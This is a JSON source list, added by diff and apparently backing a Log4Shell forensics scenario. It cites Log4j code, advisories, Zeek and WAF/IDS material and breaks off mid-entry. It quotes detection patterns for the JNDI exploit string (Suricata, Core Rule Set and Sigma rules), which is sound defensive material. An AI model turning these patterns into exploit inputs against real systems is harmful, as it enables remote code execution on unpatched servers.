@@ -1,0 +1,2148 @@
+{
+  "scenarioId": "log4shell-dfir",
+  "author": "claude-b01",
+  "inputsHash": "eaa0a244662cbcb3",
+  "kitParts": {
+    "components/three/kit/body.ts": "c335e83645c29a24",
+    "components/three/kit/choreography.ts": "f0f1b92894e103c3",
+    "components/three/kit/parts.ts": "beb6f366c846bfa1",
+    "components/three/kit/person.ts": "dc3da07296fc51ac",
+    "components/three/kit/tags.ts": "9be1f264e37a3ef8"
+  },
+  "sources": [
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/pattern/MessagePatternConverter.java",
+      "passage": "if (workingBuilder.charAt(i) == '$' && workingBuilder.charAt(i + 1) == '{') ... config.getStrSubstitutor().replace(event, value)"
+    },
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "2.14.1 registers strLookupMap.put(LOOKUP_KEY_JNDI, ... JndiLookup) without a condition"
+    },
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/StrSubstitutor.java",
+      "passage": "substitute(event, bufName, 0, bufName.length()) solves the inner part, then resolveVariable(event, varName, buf, startPos, endPos)"
+    },
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "if (JndiManager.isJndiLookupEnabled()) { strLookupMap.put(LOOKUP_KEY_JNDI, ..."
+    },
+    {
+      "url": "https://github.com/apache/logging-log4j2/blob/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/pattern/MessagePatternConverter.java",
+      "passage": "The {} option will be ignored. Message Lookups are no longer supported."
+    },
+    {
+      "url": "https://logging.apache.org/log4j/2.x/release-notes.html",
+      "passage": "2.17.1 Release date 2021-12-27; 2.17.0: Limit JNDI to the java protocol only; 2.16.0 (2021-12-13): Disable JNDI by default, Completely remove support for Message Lookups"
+    },
+    {
+      "url": "https://repo1.maven.org/maven2/org/apache/logging/log4j/log4j-core/",
+      "passage": "2.16.0/ 2021-12-13 05:41; 2.17.0/ 2021-12-18 01:58; 2.17.1/ 2021-12-27 23:30"
+    },
+    {
+      "url": "https://logging.apache.org/security.html",
+      "passage": "CVE-2021-44228: 10.0 CRITICAL, Versions affected [2.0-beta9, 2.3.1) ∪ [2.4, 2.12.2) ∪ [2.13.0, 2.15.0)"
+    },
+    {
+      "url": "https://www.mail-archive.com/log4j-user@logging.apache.org/msg18084.html",
+      "passage": "Quotes the Apache page: Other insufficient mitigation measures are: setting system property log4j2.formatMsgNoLookups ... for releases >= 2.10"
+    },
+    {
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2021-44228",
+      "passage": "From log4j 2.15.0, this behavior has been disabled by default. From version 2.16.0 ... this functionality has been completely removed. Score 10.0"
+    },
+    {
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2021-45046",
+      "passage": "the fix to address CVE-2021-44228 in Apache Log4j 2.15.0 was incomplete in certain non-default configurations. Score 9.0"
+    },
+    {
+      "url": "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json",
+      "passage": "CVE-2021-44228 dateAdded 2021-12-10; CVE-2021-45046 dateAdded 2023-05-01"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a",
+      "passage": "there are many ways to obfuscate the exploit string; Organizations should block outbound LDAP or use an allowlist; upgrade to Log4j version 2.17.0 ... Java 7, upgrade to Log4j version 2.12.3"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance",
+      "passage": "Organizations are urged to upgrade to Log4j 2.17.1 (Java 8), 2.12.4 (Java 7) and 2.3.2 (Java 6)"
+    },
+    {
+      "url": "https://mbechler.github.io/2021/12/10/PSA_Log4Shell_JNDI_Injection",
+      "passage": "up to Java 8u191 there is a direct path from a controlled JNDI lookup to remote classloading of arbitrary code ... However, exploitation does not end there."
+    },
+    {
+      "url": "https://github.com/openjdk/jdk8u/blob/jdk8u181-b13/jdk/src/share/classes/com/sun/jndi/ldap/LdapCtx.java",
+      "passage": "cons.setSearchScope(SearchControls.OBJECT_SCOPE), so the scope base in the sample is right"
+    },
+    {
+      "url": "https://github.com/zeek/zeek/blob/v7.0.0/testing/btest/Baseline/scripts.base.protocols.ldap.diff_port/conn.log",
+      "passage": "10.0.0.1 25936 10.0.0.2 32681 tcp ldap_tcp"
+    },
+    {
+      "url": "https://github.com/zeek/zeek/blob/master/scripts/base/protocols/ldap/main.zeek",
+      "passage": "fields scope, base_object, result_count, result of LDAP::SearchInfo"
+    },
+    {
+      "url": "https://github.com/zeek/zeek/blob/master/scripts/base/protocols/http/main.zeek",
+      "passage": "we record the original host header, including any port specification if present"
+    },
+    {
+      "url": "https://github.com/OISF/suricata/blob/main-7.0.x/suricata.yaml.in",
+      "passage": "EXTERNAL_NET: \"!$HOME_NET\""
+    },
+    {
+      "url": "https://rules.emergingthreats.net/open/suricata-7.0/rules/emerging-exploit.rules",
+      "passage": "sid:2034647, content:\"|24 7b|jndi|3a|ldap|3a 2f 2f|\"; nocase"
+    },
+    {
+      "url": "https://github.com/coreruleset/coreruleset/blob/main/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf",
+      "passage": "944150: This rule attempts to detect two things: Nested use of ${ ; use of ${jndi:... without the closing bracket"
+    },
+    {
+      "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_java_children.yml",
+      "passage": "id: d292e0af-9a18-420c-9525-ec0ac3936892, ParentImage|endswith: '/java'"
+    },
+    {
+      "url": "https://nginx.org/en/docs/dev/development_guide.html",
+      "passage": "Log phase handlers are called at the very end of request processing, right before freeing the request."
+    },
+    {
+      "url": "https://nginx.org/en/docs/http/ngx_http_log_module.html",
+      "passage": "The predefined combined format has no field for X-Api-Version"
+    },
+    {
+      "url": "https://github.com/torvalds/linux/blob/v5.10/net/ipv4/netfilter/nf_log_ipv4.c",
+      "passage": "if (in != NULL) dump_ipv4_mac_header(m, loginfo, skb); ... nf_log_buf_add(m, \"MAC=\")"
+    },
+    {
+      "url": "https://github.com/torvalds/linux/blob/v5.10/kernel/audit.c",
+      "passage": "\" ppid=%d pid=%d auid=%u uid=%u gid=%u\" \" euid=%u suid=%u fsuid=%u\""
+    },
+    {
+      "url": "https://attack.mitre.org/campaigns/C0017/",
+      "passage": "APT41 exploited CVE-2021-44207 in the USAHerds application and CVE-2021-44228 in Log4j; First Seen: May 2021, Last Seen: February 2022"
+    },
+    {
+      "url": "https://attack.mitre.org/groups/G0096/",
+      "passage": "Associated Groups: Wicked Panda, Brass Typhoon, BARIUM"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa22-320a",
+      "passage": "exploited the Log4Shell vulnerability in an unpatched VMware Horizon server, installed XMRig crypto mining software"
+    },
+    {
+      "url": "https://www.crowdstrike.com/en-us/blog/overwatch-exposes-aquatic-panda-in-possession-of-log-4-shell-exploit-tools/",
+      "passage": "suspicious activity stemming from a Tomcat process running under a vulnerable VMware Horizon instance at a large academic institution"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/directives/ed-22-02-mitigate-apache-log4j-vulnerability-closed",
+      "passage": "CISA has closed ED 22-02 and transitioned required actions for Log4J vulnerability to CISA's BOD 22-01"
+    },
+    {
+      "url": "https://www.microsoft.com/en-us/security/blog/2021/12/11/guidance-for-preventing-detecting-and-hunting-for-cve-2021-44228-log4j-2-exploitation/",
+      "passage": "The vast majority of traffic observed by Microsoft remains mass scanners; running a lower or upper command within the exploitation string"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/pattern/MessagePatternConverter.java",
+      "passage": "if (workingBuilder.charAt(i) == '$' && workingBuilder.charAt(i + 1) == '{') { ... workingBuilder.append(config.getStrSubstitutor().replace(event, value));"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "strLookupMap.put(LOOKUP_KEY_JNDI, Loader.newCheckedInstanceOf(\"org.apache.logging.log4j.core.lookup.JndiLookup\", StrLookup.class));"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "if (JndiManager.isJndiLookupEnabled()) { try { ... strLookupMap.put(LOOKUP_KEY_JNDI, ..."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/net/JndiManager.java",
+      "passage": "return PropertiesUtil.getProperties().getBooleanProperty(PREFIX + subKey, false);"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/src/changes/changes.xml",
+      "passage": "release version=\"2.17.1\" date=\"2021-12-27\"; 2.17.0: \"Limit JNDI to the java protocol only.\"; 2.16.0: \"Disable JNDI by default.\" and \"Completely remove support for Message Lookups.\"; 2.15.0: \"Pattern layout no longer enables lookups within message text by default\""
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/src/site/markdown/security.md",
+      "passage": "Other insufficient mitigation measures are: setting system property `log4j2.formatMsgNoLookups` ... to `true` for releases >= 2.10"
+    },
+    {
+      "url": "https://logging.apache.org/security.html",
+      "passage": "CVE-2021-44228: Versions affected [2.0-beta9, 2.3.1) ∪ [2.4, 2.12.2) ∪ [2.13.0, 2.15.0)"
+    },
+    {
+      "url": "https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2021-44228",
+      "passage": "From log4j 2.15.0, this behavior has been disabled by default. From version 2.16.0 (along with 2.12.2, 2.12.3, and 2.3.1), this functionality has been completely removed. (baseScore 10.0)"
+    },
+    {
+      "url": "https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2021-44832",
+      "passage": "This issue is fixed by limiting JNDI data source names to the java protocol in Log4j2 versions 2.17.1, 2.12.4, and 2.3.2."
+    },
+    {
+      "url": "https://repo1.maven.org/maven2/org/apache/logging/log4j/log4j-core/",
+      "passage": "2.17.1/ 2021-12-27 23:30"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/cisagov/kev-data/main/known_exploited_vulnerabilities.json",
+      "passage": "CVE-2021-44228 dateAdded 2021-12-10; CVE-2021-45046 dateAdded 2023-05-01"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a",
+      "passage": "Be aware that there are many ways to obfuscate the exploit string. Do not depend on one detection method to work all the time."
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa22-320a",
+      "passage": "cyber threat actors exploited the Log4Shell vulnerability in an unpatched VMware Horizon server, installed XMRig crypto mining software"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa22-174a",
+      "passage": "Since December 2021, multiple cyber threat actor groups have exploited [T1190] Log4Shell on unpatched, public-facing VMware Horizon and UAG servers"
+    },
+    {
+      "url": "https://attack.mitre.org/campaigns/C0017/",
+      "passage": "During C0017, APT41 exploited CVE-2021-44207 in the USAHerds application and CVE-2021-44228 in Log4j ... First Seen: May 2021, Last Seen: February 2022"
+    },
+    {
+      "url": "https://www.crowdstrike.com/en-us/blog/overwatch-exposes-aquatic-panda-in-possession-of-log-4-shell-exploit-tools/",
+      "passage": "OverWatch uncovered suspicious activity stemming from a Tomcat process running under a vulnerable VMware Horizon instance at a large academic institution"
+    },
+    {
+      "url": "https://mbechler.github.io/2021/12/10/PSA_Log4Shell_JNDI_Injection/",
+      "passage": "So, up to Java 8u191 there is a direct path from a controlled JNDI lookup to remote classloading of arbitrary code."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/openjdk/jdk8u/master/jdk/src/share/classes/com/sun/jndi/ldap/Obj.java",
+      "passage": "JAVA_ATTRIBUTES contains \"javaCodeBase\""
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v6.1.0/scripts/base/protocols/ldap/main.zeek",
+      "passage": "scopes: set[string] &log &optional; ... base_objects: vector of string &log &optional; ... results: set[string] &log &optional;"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v6.2.0/NEWS",
+      "passage": "For ldap_search.log, the following fields were changed: base_objects: vector of string is now base_object: string ... results: set[string] is now result: string; scopes: set[string] is now scope: string"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v7.0.0/testing/btest/Baseline/scripts.base.protocols.ldap.diff_port/conn.log",
+      "passage": "10.0.0.1 25936 10.0.0.2 32681 tcp ldap_tcp"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v7.0.0/scripts/base/protocols/conn/main.zeek",
+      "passage": "event connection_state_remove(c: connection) &priority=-5 { Log::write(Conn::LOG, c$conn); }"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v7.0.0/scripts/base/init-bare.zeek",
+      "passage": "Upon seeing a normal connection close, flush state after this much time. const tcp_close_delay = 5 secs &redef;"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v6.1.0/scripts/base/protocols/http/main.zeek",
+      "passage": "we record the original host header, including any port specification if present."
+    },
+    {
+      "url": "https://api.github.com/repos/zeek/zeek/releases/tags/v6.1.0",
+      "passage": "\"published_at\": \"2023-10-13T18:57:19Z\""
+    },
+    {
+      "url": "https://rules.emergingthreats.net/open/suricata-5.0/rules/emerging-exploit.rules",
+      "passage": "content:\"|24 7b|jndi|3a|ldap|3a 2f 2f|\"; nocase; ... sid:2034647; ... created_at 2021_12_10"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/coreruleset/coreruleset/main/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf",
+      "passage": "@rx (?i)(?:\\$|&dollar;?)(?:\\{|&l(?:brace|cub);?)(?:[^\\}]{0,15}(?:\\$|&dollar;?)(?:\\{|&l(?:brace|cub);?)|jndi|ctx) ... id:944150"
+    },
+    {
+      "url": "https://api.github.com/repos/coreruleset/coreruleset/pulls/2349",
+      "passage": "log4j / log4shell defense: new rules 932131, 944140, 944141; created_at 2022-01-07, merged_at 2022-04-06"
+    },
+    {
+      "url": "https://api.github.com/repos/coreruleset/coreruleset/pulls/2349/commits",
+      "passage": "2022-04-05T14:18:46Z Changed rule numbers to 94415x to avoid conflict with new rule 944140"
+    },
+    {
+      "url": "https://coreruleset.org/20211213/crs-and-log4j-log4shell-cve-2021-44228/",
+      "passage": "2021-12-15 09:00 CET: Added rule 1005 as new generic rule."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/SigmaHQ/sigma/master/rules/linux/process_creation/proc_creation_lnx_susp_java_children.yml",
+      "passage": "id: d292e0af-9a18-420c-9525-ec0ac3936892 ... ParentImage|endswith: '/java'"
+    },
+    {
+      "url": "https://nginx.org/en/docs/http/ngx_http_log_module.html",
+      "passage": "log_format combined '$remote_addr - $remote_user [$time_local] ' '\"$request\" $status $body_bytes_sent ' '\"$http_referer\" \"$http_user_agent\"';"
+    },
+    {
+      "url": "https://api.github.com/repos/coreruleset/coreruleset/issues/2331/comments?per_page=100",
+      "passage": "2021-12-13T08:34:43Z: 'New blog post about CRS and this vulnerability'. 2021-12-15T08:17:32Z: 'I've update the blog post at https://coreruleset.org/20211213/crs-and-log4j-log4shell-cve-2021-44228/ with a new generic rule 1005 based on the idea above. Much simpler now.'"
+    },
+    {
+      "url": "https://web.archive.org/web/20211213082932/https://coreruleset.org/20211213/crs-and-log4j-log4shell-cve-2021-44228/",
+      "passage": "The snapshot of 13 December 2021 contains only id:1000 (regex \\${[^}]*\\${ , nested expressions) and id:1001. Changelog: '2021-12-13 09:00 CET: Publication'. There is no id:1005."
+    },
+    {
+      "url": "https://coreruleset.org/20211213/crs-and-log4j-log4shell-cve-2021-44228/",
+      "passage": "'This is an evolving blog post'. Rule id:1005 with '@rx (?:\\${[^}]{0,4}\\${|\\${(?:jndi|ctx))'. 'Detect nested use of ${ - this literally kills all the evasions we have seen'."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/coreruleset/coreruleset/main/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf",
+      "passage": "id:944150, msg 'Potential Remote Command Execution: Log4j / Log4shell'. The regex matches a nested '${' or jndi or ctx after '${'."
+    },
+    {
+      "url": "https://rules.emergingthreats.net/open/suricata-5.0/rules/emerging-exploit.rules",
+      "passage": "sid:2034647, 'ET EXPLOIT Apache log4j RCE Attempt (http ldap) (CVE-2021-44228)', content:\"|24 7b|jndi|3a|ldap|3a 2f 2f|\"; nocase; created_at 2021_12_10"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/pattern/MessagePatternConverter.java",
+      "passage": "'The {} option will be ignored. Message Lookups are no longer supported.' The format() methods contain no search for '${'."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "if (!clazz.getName().equals(\"org.apache.logging.log4j.core.lookup.JndiLookup\") || JndiManager.isJndiLookupEnabled()) { strLookupMap.put(...)"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "private final Map<String, StrLookup> strLookupMap = new HashMap<>(); the key jndi is registered without any condition. The keys env, lower, upper and date are present."
+    },
+    {
+      "url": "https://logging.apache.org/security.html",
+      "passage": "CVE-2021-44228: 10.0 CRITICAL, versions affected [2.0-beta9, 2.3.1) ∪ [2.4, 2.12.2) ∪ [2.13.0, 2.15.0). CVE-2021-45046: 'the fix to address CVE-2021-44228 in Log4j 2.15.0 was incomplete in certain non-default configurations'."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/src/site/markdown/security.md",
+      "passage": "'Other insufficient mitigation measures are: setting system property log4j2.formatMsgNoLookups ... to true for releases >= 2.10'"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.15.0/RELEASE-NOTES.md",
+      "passage": "'Pattern layout no longer enables lookups within message text by default'"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.16.0/RELEASE-NOTES.md",
+      "passage": "'Disable JNDI by default.' 'Completely remove support for Message Lookups.'"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.0/RELEASE-NOTES.md",
+      "passage": "'Remove LDAP and LDAPS as supported protocols from JNDI.'"
+    },
+    {
+      "url": "https://repo1.maven.org/maven2/org/apache/logging/log4j/log4j-core/",
+      "passage": "2.17.1 is dated 2021-12-27 23:30, so it was available for the rebuild on 28/29 December 2021."
+    },
+    {
+      "url": "https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2021-44228",
+      "passage": "Published 2021-12-10, base score 10.0. 'From log4j 2.15.0, this behavior has been disabled by default. From version 2.16.0 ... this functionality has been completely removed.'"
+    },
+    {
+      "url": "https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2021-45046",
+      "passage": "Base score 9.0. 'when the logging configuration uses a non-default Pattern Layout with either a Context Lookup ... or a Thread Context Map pattern'"
+    },
+    {
+      "url": "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json",
+      "passage": "CVE-2021-44228 dateAdded 2021-12-10. CVE-2021-45046 dateAdded 2023-05-01."
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance",
+      "passage": "'(Updated December 28, 2021) Organizations are urged to upgrade to Log4j 2.17.1 (Java 8), 2.12.4 (Java 7) and 2.3.2 (Java 6)'"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a",
+      "passage": "'Be aware that there are many ways to obfuscate the exploit string.' 'Organizations should block outbound LDAP or use an allowlist for outbound LDAP to known good destinations.' 'widespread scanning of the Log4j vulnerability to gain access to networks to deploy cryptomining and botnet malware'"
+    },
+    {
+      "url": "https://mbechler.github.io/2021/12/10/PSA_Log4Shell_JNDI_Injection",
+      "passage": "'only addressed later as CVE-2018-3149 in Java 8u191. So, up to Java 8u191 there is a direct path from a controlled JNDI lookup to remote classloading of arbitrary code. ... However, exploitation does not end there.'"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v6.2.0/scripts/base/protocols/ldap/main.zeek",
+      "passage": "if (opcode == LDAP::ProtocolOpcode_SEARCH_RESULT_DONE) { ... Log::write(LDAP::LDAP_SEARCH_LOG, sm);"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v6.2.0/scripts/base/protocols/conn/main.zeek",
+      "passage": "event connection_state_remove(c: connection) &priority=-5 { Log::write(Conn::LOG, c$conn); }"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v6.2.0/NEWS",
+      "passage": "'base_objects: vector of string is now base_object: string', 'results: set[string] is now result: string', 'scopes: set[string] is now scope: string'"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v6.2.0/scripts/base/protocols/http/main.zeek",
+      "passage": "'we record the original host header, including any port specification if present.' This confirms host 198.51.100.42:8888 in http.log."
+    },
+    {
+      "url": "https://api.github.com/repos/zeek/zeek/releases/tags/v6.2.0",
+      "passage": "published_at 2024-02-20T20:17:28Z"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/torvalds/linux/v5.10/net/ipv4/ip_forward.c",
+      "passage": "ip_decrease_ttl(iph) runs before NF_HOOK(NFPROTO_IPV4, NF_INET_FORWARD, ...), so TTL=63 in the forward log is right."
+    },
+    {
+      "url": "https://nginx.org/en/docs/http/ngx_http_log_module.html",
+      "passage": "'Requests are logged in the context of a location where processing ends.' The predefined combined format has only $http_referer and $http_user_agent as header fields."
+    },
+    {
+      "url": "https://openjdk.org/jeps/254",
+      "passage": "'char array, using two bytes (sixteen bits) for each character'"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/SigmaHQ/sigma/master/rules/linux/process_creation/proc_creation_lnx_susp_java_children.yml",
+      "passage": "id d292e0af-9a18-420c-9525-ec0ac3936892, ParentImage|endswith: '/java'"
+    },
+    {
+      "url": "https://attack.mitre.org/campaigns/C0017/",
+      "passage": "'First Seen: May 2021, Last Seen: February 2022'. 'APT41 exploited CVE-2021-44207 in the USAHerds application and CVE-2021-44228 in Log4j'"
+    },
+    {
+      "url": "https://attack.mitre.org/groups/G0096/",
+      "passage": "'Associated Groups: Wicked Panda, Brass Typhoon, BARIUM'"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa22-320a",
+      "passage": "'exploited the Log4Shell vulnerability in an unpatched VMware Horizon server, installed XMRig crypto mining software, moved laterally to the domain controller (DC), compromised credentials'"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa22-174a",
+      "passage": "'Since December 2021, multiple threat actor groups have exploited Log4Shell on unpatched, public-facing VMware Horizon and UAG servers.'"
+    },
+    {
+      "url": "https://www.crowdstrike.com/en-us/blog/overwatch-exposes-aquatic-panda-in-possession-of-log-4-shell-exploit-tools/",
+      "passage": "'suspicious activity stemming from a Tomcat process running under a vulnerable VMware Horizon instance at a large academic institution'"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/directives/ed-22-02-mitigate-apache-log4j-vulnerability-closed",
+      "passage": "'CISA has closed ED 22-02 and transitioned required actions for Log4J vulnerability to CISA's BOD 22-01'"
+    },
+    {
+      "url": "https://www.microsoft.com/en-us/security/blog/2021/12/11/guidance-for-preventing-detecting-and-hunting-for-cve-2021-44228-log4j-2-exploitation/",
+      "passage": "'The vast majority of traffic observed by Microsoft remains mass scanners'. 'being used by multiple tracked nation-state activity groups'. 'attackers started exploiting the CVE-2021-44228 vulnerability in internet-facing systems running VMware Horizon'"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/JndiLookup.java",
+      "passage": "return Objects.toString(jndiManager.lookup(jndiName), null); } catch (final NamingException e) { LOGGER.warn(LOOKUP, \"Error looking up JNDI resource [{}].\", jndiName, e); return null; }"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/StrSubstitutor.java",
+      "passage": "final StringBuilder bufName = new StringBuilder(varNameExpr); substitute(event, bufName, 0, bufName.length()); ... String varValue = resolveVariable(event, varName, buf, startPos, endPos); if (varValue == null) { varValue = varDefaultValue; } if (varValue != null) { ... buf.replace(startPos, endPos, varValue);"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java",
+      "passage": "if (JndiManager.isJndiLookupEnabled()) { try { strLookupMap.put(LOOKUP_KEY_JNDI, ..."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.12.4/log4j-core/src/main/java/org/apache/logging/log4j/core/pattern/MessagePatternConverter.java",
+      "passage": "The file contains no call of StrSubstitutor and no search for \"${\". The same is true of the file at rel/2.3.2."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.0/RELEASE-NOTES.md",
+      "passage": "Remove LDAP and LDAPS as supported protocols from JNDI."
+    },
+    {
+      "url": "https://logging.apache.org/security.html",
+      "passage": "CVE-2021-44228, versions affected: [2.0-beta9, 2.3.1) ∪ [2.4, 2.12.2) ∪ [2.13.0, 2.15.0)"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.17.1/src/site/markdown/security.md",
+      "passage": "Other insufficient mitigation measures are: setting system property log4j2.formatMsgNoLookups or environment variable LOG4J_FORMAT_MSG_NO_LOOKUPS to true for releases >= 2.10"
+    },
+    {
+      "url": "https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2021-44228",
+      "passage": "Apache Log4j2 2.0-beta9 through 2.15.0 (excluding security releases 2.12.2, 2.12.3, and 2.3.1) ... From log4j 2.15.0, this behavior has been disabled by default. From version 2.16.0 (along with 2.12.2, 2.12.3, and 2.3.1), this functionality has been completely removed."
+    },
+    {
+      "url": "https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2021-44832",
+      "passage": "Apache Log4j2 versions 2.0-beta7 through 2.17.0 (excluding security fix releases 2.3.2 and 2.12.4) are vulnerable ... fixed ... in Log4j2 versions 2.17.1, 2.12.4, and 2.3.2."
+    },
+    {
+      "url": "https://mbechler.github.io/2021/12/10/PSA_Log4Shell_JNDI_Injection",
+      "passage": "So, up to Java 8u191 there is a direct path from a controlled JNDI lookup to remote classloading"
+    },
+    {
+      "url": "https://coreruleset.org/20211213/crs-and-log4j-log4shell-cve-2021-44228/",
+      "passage": "Detect nested use of ${ - this literally kills all the evasions we have seen ... id:1005"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/coreruleset/coreruleset/main/rules/REQUEST-944-APPLICATION-ATTACK-JAVA.conf",
+      "passage": "id:944150 ... msg:'Potential Remote Command Execution: Log4j / Log4shell'"
+    },
+    {
+      "url": "https://rules.emergingthreats.net/open/suricata-5.0/rules/emerging-exploit.rules",
+      "passage": "content:\"|24 7b|jndi|3a|ldap|3a 2f 2f|\"; nocase; ... sid:2034647"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/master/NEWS",
+      "passage": "For ldap_search.log ... base_objects: vector of string is now base_object: string ... results: set[string] is now result: string ... scopes: set[string] is now scope: string"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/zeek/zeek/v7.0.0/scripts/base/protocols/http/main.zeek",
+      "passage": "Order of the logged fields: ... method, host, uri, referrer, version, user_agent, origin, request_body_len, response_body_len, status_code, status_msg ..."
+    },
+    {
+      "url": "https://api.github.com/repos/zeek/spicy-ldap",
+      "passage": "description: LDAP analyzer, created_at: 2021-11-08T15:10:29Z"
+    },
+    {
+      "url": "https://nginx.org/en/docs/http/ngx_http_log_module.html",
+      "passage": "Opened for the predefined \"combined\" log format, which has no field for X-Api-Version."
+    },
+    {
+      "url": "https://attack.mitre.org/campaigns/C0017/",
+      "passage": "During C0017, APT41 exploited CVE-2021-44207 in the USAHerds application and CVE-2021-44228 in Log4j"
+    },
+    {
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa22-320a",
+      "passage": "cyber threat actors exploited the Log4Shell vulnerability in an unpatched VMware Horizon server, installed XMRig"
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/pattern/MessagePatternConverter.java",
+      "passage": "format(): if charAt(i) == '$' && charAt(i + 1) == '{' ... workingBuilder.append(config.getStrSubstitutor().replace(event, value)). Confirms step 2 and the board of step 2."
+    },
+    {
+      "url": "https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/StrSubstitutor.java",
